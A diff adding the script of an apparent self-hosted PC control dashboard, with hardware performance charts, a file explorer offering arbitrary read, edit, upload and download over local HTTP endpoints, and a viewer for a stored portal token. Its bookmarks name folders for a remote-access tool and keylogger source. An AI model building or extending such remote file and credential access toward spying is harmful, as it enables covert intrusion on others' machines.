+  $id('launch-rtss').style.display=(src.rtssInstalled&&!src.rtss)?'':'none';
+  $id('launch-ab').style.display=(src.afterburnerInstalled&&!src.afterburner)?'':'none';
+
+  var f=d.fps||{};
+  $id('m-fps').textContent=(f.cur!=null)?Math.round(f.cur)+' FPS':'--';
+  $id('m-ft').textContent=(f.ft!=null)?(Number(f.ft).toFixed(1)+' ms frame'):'';
+  $id('m-fps-api').textContent=[f.api,f.res].filter(Boolean).join(' ')||'--';
+  var fm=[],fs=[];
+  if(f.app)fm.push(f.app);
+  if(f.min!=null)fs.push('min '+Math.round(f.min)); if(f.avg!=null)fs.push('avg '+Math.round(f.avg));
+  if(f.max!=null)fs.push('max '+Math.round(f.max)); if(f.low1!=null)fs.push('1% low '+Math.round(f.low1));
+  if(fs.length)fm.push(fs.join(' | '));
+  $id('m-fps-meta').textContent=fm.join(' \u00b7 ')||(src.rtss?'RTSS active (no 3D frame yet)':'Start RTSS for live FPS');
+  pushHist(perfHist.fps,f.cur); drawChart('c-fps',perfHist.fps,null,'#ff9e44');
+
+  var g=d.gpu||{};
+  $id('m-gpu-name').textContent=String(g.name||'--').replace(/^NVIDIA GeForce /i,'');
+  $id('m-gpu-util').textContent=(g.util!=null)?Math.round(g.util)+'%':'--';
+  $id('m-gpu-temp').textContent=(g.temp!=null)?Math.round(g.temp)+'\u00b0C':'';
+  var gm=[];
+  if(g.clock!=null)gm.push(Math.round(g.clock)+' MHz');
+  if(g.vramUsed!=null&&g.vramTotal!=null)gm.push('VRAM '+(g.vramUsed/1024).toFixed(1)+'/'+(g.vramTotal/1024).toFixed(1)+' GB');
+  if(g.power!=null)gm.push(Math.round(g.power)+' W');
+  $id('m-gpu-meta').textContent=gm.join(' \u00b7 ')||'--';
+  pushHist(perfHist.gpu,g.util); drawChart('c-gpu',perfHist.gpu,100,'#4cd97b');
+
+  var c=d.cpu||{};
+  $id('m-cpu-name').textContent=String(c.name||'CPU').replace(/\(R\)|\(TM\)/g,'').trim();
+  $id('m-cpu-util').textContent=(c.util!=null)?Math.round(c.util)+'%':'--';
+  $id('m-cpu-temp').textContent=(c.temp!=null)?Math.round(c.temp)+'\u00b0C':'';
+  var cm=[];
+  if(c.clock!=null)cm.push(Math.round(c.clock)+' MHz');
+  if(c.cores!=null)cm.push(c.cores+' cores');
+  $id('m-cpu-meta').textContent=cm.join(' \u00b7 ')||'--';
+  pushHist(perfHist.cpu,c.util); drawChart('c-cpu',perfHist.cpu,100,'#38bdf8');
+
+  var r=d.ram||{};
+  $id('m-ram-util').textContent=(r.pct!=null)?Math.round(r.pct)+'%':((r.used!=null&&r.total!=null)?Math.round(r.used/r.total*100)+'%':'--');
+  $id('m-ram-used').textContent=(r.used!=null)?fmtSize(r.used):'';
+  $id('m-ram-total').textContent=(r.total!=null)?'of '+fmtSize(r.total):'';
+  var rm=[]; if(r.name)rm.push(r.name);
+  $id('m-ram-meta').textContent=rm.join(' \u00b7 ')||'--';
+  pushHist(perfHist.ram,(r.pct!=null)?r.pct:((r.used!=null&&r.total!=null)?r.used/r.total*100:null)); drawChart('c-ram',perfHist.ram,100,'#a78bfa');
+}
+function refreshPerf(){ return jget('/api/perf').then(renderPerf).catch(function(){}); }
+$id('launch-rtss').onclick=function(){ fetch('/api/monlaunch?app=rtss').then(function(){ setTimeout(refreshPerf,1500); }); };
+$id('launch-ab').onclick=function(){ fetch('/api/monlaunch?app=afterburner').then(function(){ setTimeout(refreshPerf,2000); }); };
+$id('osdbtn').onclick=function(){ var on=$id('osdbtn').classList.contains('on'); fetch('/api/osd?state='+(on?'off':'on')).then(function(r){return r.json();}).then(function(j){ toast('OSD '+(j.osd?'ON':'OFF')); refreshPerf(); }); };
+
+/* ================= file explorer ================= */
+var fsCur='', fsClip=null;
+var BOOKMARKS=[['ADMIN','C:\\ADMIN'],['Shows','C:\\ADMIN\\shows'],['Modules','C:\\ADMIN\\modules'],['Uploads','C:\\ADMIN\\uploads'],['Tools','C:\\ADMIN\\tools'],['Media','C:\\ADMIN\\media'],['DuplexSpy','C:\\ADMIN\\duplexspy'],['Keylogger src','C:\\ADMIN\\stealthkeylogger'],['Logs','C:\\ADMIN\\logs']];
+function fsJoin(dir,name){ return (/[\\]$/).test(dir)?dir+name:dir+'\\'+name; }
+function fsRenderRoots(d){
+  var sel=$id('fsroot'); if(sel.options.length) return;
+  for(var i=0;i<(d.drives||[]).length;i++){ var o=document.createElement('option'); o.value=d.drives[i].path; o.textContent=(d.drives[i].label?d.drives[i].label+' ':'')+d.drives[i].path; sel.appendChild(o); }
+  for(i=0;i<(d.places||[]).length;i++){ var p=d.places[i]; var op=document.createElement('option'); op.value=p.path; op.textContent='\u2514 '+p.name; sel.appendChild(op); }
+  var bm=$id('fsbmarks'); bm.innerHTML='';
+  for(i=0;i<BOOKMARKS.length;i++){
+    (function(b){
+      var btn=document.createElement('button'); btn.className='bmk'; btn.setAttribute('data-p',b[1]);
+      btn.innerHTML=ic('folder')+'<span>'+esc(b[0])+'</span>';
+      btn.onclick=function(){ fsGo(b[1]); };
+      bm.appendChild(btn);
+    })(BOOKMARKS[i]);
+  }
+}
+function fsMarkBm(){
+  var chips=document.querySelectorAll('#fsbmarks .bmk');
+  for(var i=0;i<chips.length;i++) chips[i].classList.toggle('on', fsCur===chips[i].getAttribute('data-p'));
+}
+function fsGo(path){ $id('fspath').value=path; $id('fsq').value=''; $id('fssearchres').innerHTML=''; fsLoad(); }
+$id('fsgo').onclick=function(){ fsGo($id('fspath').value.trim()); };
+$id('fspath').onkeydown=function(e){ if(e.key==='Enter') fsGo(this.value.trim()); };
+$id('fsroot').onchange=function(){ fsGo(this.value); };
+$id('fsgo2').onclick=function(){ var q=$id('fsq').value.trim(); if(!q) return; jget('/api/fs/search?dir='+encodeURIComponent(fsCur)+'&q='+encodeURIComponent(q)).then(function(d){ fsRenderSearch(d,q); }).catch(function(){ toast('Search failed','bad'); }); };
+$id('fsq').onkeydown=function(e){ if(e.key==='Enter') $id('fsgo2').click(); };
+function fsRenderSearch(d,q){
+  var box=$id('fssearchres'); box.innerHTML='';
+  var res=(d&&d.results)||[];
+  var head=document.createElement('p'); head.className='sub'; head.style.padding='10px 4px 2px';
+  head.textContent=res.length?(res.length+' result'+(res.length>1?'s':'')+' for \u201c'+q+'\u201d'):'No results.';
+  box.appendChild(head);
+  for(var i=0;i<res.length;i++){
+    (function(r){
+      var row=document.createElement('div'); row.className='frow';
+      row.innerHTML='<span class="fic'+(r.isDir?' dir':'')+'">'+ic(r.isDir?'folder':'file')+'</span><span class="fn"><b>'+esc(r.name)+'</b><small>'+esc(r.path)+'</small></span>';
+      var acts=document.createElement('span'); acts.className='fa';
+      var bo=document.createElement('button'); bo.className='btn xs'; bo.innerHTML=ic('open')+'<span>Open path</span>';
+      bo.onclick=function(){ if(r.isDir){ fsGo(r.path); } else { fsPreview(r.path); } };
+      acts.appendChild(bo); row.appendChild(acts); box.appendChild(row);
+    })(res[i]);
+  }
+}
+function extIcon(ext){ ext=(ext||'').toLowerCase();
+  if(['.mp4','.mkv','.avi','.mov','.webm'].indexOf(ext)>=0) return 'play';
+  if(['.mp3','.wav','.flac','.ogg','.m4a','.wma'].indexOf(ext)>=0) return 'vol';
+  if(['.png','.jpg','.jpeg','.gif','.bmp','.webp'].indexOf(ext)>=0) return 'monitor';
+  if(['.zip','.7z','.rar','.gz'].indexOf(ext)>=0) return 'zip';
+  if(['.exe','.dll','.bat','.ps1','.vbs','.msi'].indexOf(ext)>=0) return 'term';
+  return 'file'; }
+function fsLoad(){
+  return jget('/api/fs/list?path='+encodeURIComponent(fsCur)).then(function(d){
+    if(!d.ok){ toast(d.error||'Cannot open folder','bad'); return; }
+    fsCur=d.path; $id('fspath').value=fsCur; fsMarkBm();
+    var box=$id('fslist'); box.innerHTML=''; $id('fssearchres').innerHTML='';
+    if(d.parent && d.parent!==d.path){
+      var up=document.createElement('div'); up.className='frow'; up.style.cursor='pointer';
+      up.innerHTML='<span class="fic dir">'+ic('folder')+'</span><span class="fn"><b>..</b><small>'+esc(d.parent)+'</small></span>';
+      up.onclick=function(){ fsGo(d.parent); }; box.appendChild(up);
+    }
+    var items=d.items||[];
+    if(!items.length){ var e=document.createElement('p'); e.className='sub'; e.style.padding='12px 4px'; e.textContent='Empty folder.'; box.appendChild(e); }
+    for(var i=0;i<items.length;i++){
+      (function(it){
+        var full=fsJoin(fsCur,it.name);
+        var row=document.createElement('div'); row.className='frow';
+        row.innerHTML='<span class="fic'+(it.isDir?' dir':'')+'">'+ic(it.isDir?'folder':extIcon(it.ext))+'</span>'
+          +'<span class="fn"><b>'+esc(it.name)+'</b><small>'+(it.isDir?'folder':fmtSize(it.size)+' \u00b7 '+(it.mod||''))+'</small></span>';
+        row.style.cursor='pointer';
+        row.onclick=function(ev){ if(ev.target.closest('.fa')) return; if(it.isDir) fsGo(full); else fsPreview(full); };
+        var acts=document.createElement('span'); acts.className='fa';
+        function ab(icon,label,fn,tip){ var b=document.createElement('button'); b.className='btn xs'; b.innerHTML=ic(icon)+(label?'<span>'+label+'</span>':''); b.title=tip||''; b.onclick=function(ev){ ev.stopPropagation(); fn(); }; return b; }
+        if(it.isDir){
+          acts.appendChild(ab('open','Open PC',function(){ fetch('/api/fs/open?path='+encodeURIComponent(full)); }));
+          acts.appendChild(ab('copy','Copy',function(){ setClip(full,false); }));
+        } else {
+          acts.appendChild(ab('eye','Preview',function(){ fsPreview(full); }));
+          acts.appendChild(ab('dl','DL',function(){ location.href='/api/fs/download?path='+encodeURIComponent(full); },'Download'));
+          var ext=(it.ext||'').toLowerCase();
+          if(['.txt','.md','.ps1','.cs','.html','.json','.log','.ini','.bat','.vbs','.cfg','.xml','.yml'].indexOf(ext)>=0)
+            acts.appendChild(ab('edit','Edit',function(){ fsEdit(full); }));
+        }
+        acts.appendChild(ab('cut','Cut',function(){ setClip(full,true); },'Cut \u2014 move into current folder'));
+        row.appendChild(acts); box.appendChild(row);
+      })(items[i]);
+    }
+  }).catch(function(){ toast('File list failed','bad'); });
+}
+function setClip(path,move){ fsClip={path:path,move:!!move}; var bar=$id('fsclipbar'); bar.style.display='inline';
+  bar.innerHTML=(move?'Cut':'Copy')+' <code class="mono">'+esc(path)+'</code> ';
+  var pb=document.createElement('button'); pb.className='btn xs acc'; pb.innerHTML=ic('paste')+'<span>Paste here</span>';
+  pb.onclick=function(){ jget((move?'/api/fs/move':'/api/fs/copy')+'?from='+encodeURIComponent(fsClip.path)+'&to='+encodeURIComponent(fsCur)).then(function(j){ toast(j.ok?('Pasted'+(move?' (moved)':' (copied)')):(j.error||'failed'), j.ok?'ok':'bad'); fsLoad(); }); };
+  bar.appendChild(pb); }
+$id('fsmkdir').onclick=function(){ var n=prompt('Folder name?'); if(!n) return; fetch('/api/fs/mkdir?path='+encodeURIComponent(fsJoin(fsCur,n))).then(function(r){return r.json();}).then(function(j){ if(!j.ok) toast(j.error||'mkdir failed','bad'); else fsLoad(); }); };
+$id('fsnewfile').onclick=function(){ var n=prompt('File name?'); if(!n) return; post('/api/fs/write',{path:fsJoin(fsCur,n),text:''}).then(function(j){ if(!j.ok) toast(j.error||'create failed','bad'); else fsLoad(); }); };
+$id('fsuppick').onclick=function(){ $id('fsupinput').click(); };
+$id('fsupinput').onchange=function(){ uploadFs(this.files); this.value=''; };
+function uploadFs(files){ for(var i=0;i<files.length;i++){ (function(file){ var xhr=new XMLHttpRequest();
+    xhr.open('POST','/api/fs/upload?dir='+encodeURIComponent(fsCur)+'&name='+encodeURIComponent(file.name));
+    xhr.onload=function(){ toast((xhr.status<300?'Uploaded ':'Upload failed: ')+file.name, xhr.status<300?'ok':'bad'); };
+    xhr.send(file); })(files[i]); } setTimeout(fsLoad,700); }
+
+/* ================= preview modal ================= */
+var fsEditPath='';
+function openModal(title){ $id('modaltitle').textContent=title; $id('msave').style.display='none'; fsEditPath=''; $id('modalbody').innerHTML=''; $id('modal').classList.add('on'); }
+$id('mclose').onclick=function(){ $id('modal').classList.remove('on'); };
+$id('modal').onclick=function(e){ if(e.target===this) this.classList.remove('on'); };
+document.addEventListener('keydown',function(e){ if(e.key==='Escape') $id('modal').classList.remove('on'); });
+var TEXT_EXT=['.txt','.md','.ps1','.cs','.html','.json','.log','.ini','.bat','.vbs','.cfg','.xml','.yml'];
+function fsPreview(full){
+  var ext=(full.match(/\.[^.]+$/)||[''])[0].toLowerCase(), name=full.split('\\').pop();
+  if(['.png','.jpg','.jpeg','.gif','.bmp','.webp'].indexOf(ext)>=0){ openModal(name); $id('modalbody').innerHTML='<img src="/api/fs/download?path='+encodeURIComponent(full)+'" alt="'+esc(name)+'">'; return; }
+  if(['.mp4','.mkv','.mov','.webm','.avi'].indexOf(ext)>=0){ openModal(name); $id('modalbody').innerHTML='<video controls src="/api/fs/download?path='+encodeURIComponent(full)+'"></video>'; return; }
+  if(['.mp3','.wav','.flac','.ogg','.m4a','.wma'].indexOf(ext)>=0){ openModal(name); $id('modalbody').innerHTML='<audio controls src="/api/fs/download?path='+encodeURIComponent(full)+'"></audio>'; return; }
+  if(TEXT_EXT.indexOf(ext)>=0){ fetchTextPreview(full,name); return; }
+  toast('No preview for '+name+' \u2014 downloading'); location.href='/api/fs/download?path='+encodeURIComponent(full);
+}
+function fetchTextPreview(full,name){
+  openModal(name);
+  fetch('/api/fs/preview?path='+encodeURIComponent(full)).then(function(r){ return r.text(); }).then(function(txt){
+    var ta=document.createElement('textarea'); ta.id='modaltext'; ta.value=txt; ta.spellcheck=false;
+    $id('modalbody').appendChild(ta); fsEditPath=full; $id('msave').style.display='inline-flex';
+  }).catch(function(){ toast('Preview failed','bad'); });
+}
+function fsEdit(full){ fetchTextPreview(full, full.split('\\').pop()); }
+$id('msave').onclick=function(){ if(!fsEditPath) return; post('/api/fs/write',{path:fsEditPath,text:$id('modaltext').value}).then(function(j){ toast(j.ok?('Saved '+fsEditPath):(j.error||'save failed'), j.ok?'ok':'bad'); }); };
+
+/* token viewer */
+$id('pm-token').onclick=function(){ openModal('portal-token.txt'); fetch('/api/fs/preview?path='+encodeURIComponent('C:\\ADMIN\\logs\\portal-token.txt')).then(function(r){return r.text();}).then(function(t){ var ta=document.createElement('textarea'); ta.id='modaltext'; ta.value=t; $id('modalbody').appendChild(ta); }).catch(function(){ toast('Token read failed','bad'); }); };
+
+/* ================= boot + intervals ================= */
+buildKb();
+var savedTab=(function(){ try{ return localStorage.getItem('ps-tab'); }catch(e){ return null; } })();
+showTab(savedTab && ['dash','kb','media','proc','files','tools'].indexOf(savedTab)>=0 ? savedTab : 'dash');
+refresh(); refreshSys(); refreshMedia(); refreshProcs(); refreshPerf(); refreshRemaps();
+jget('/api/fs/roots').then(fsRenderRoots).catch(function(){}); fsGo('C:\\ADMIN');
+setInterval(function(){ refresh().catch(function(){ $id('hdr-stat-txt').textContent='offline'; }); },600);
+setInterval(refreshPerf,1000); setInterval(refreshMedia,1500); setInterval(refreshSys,3000);
+setInterval(refreshProcs,2000); setInterval(refreshRemaps,2000);
+</script>
+</body>
+</html>
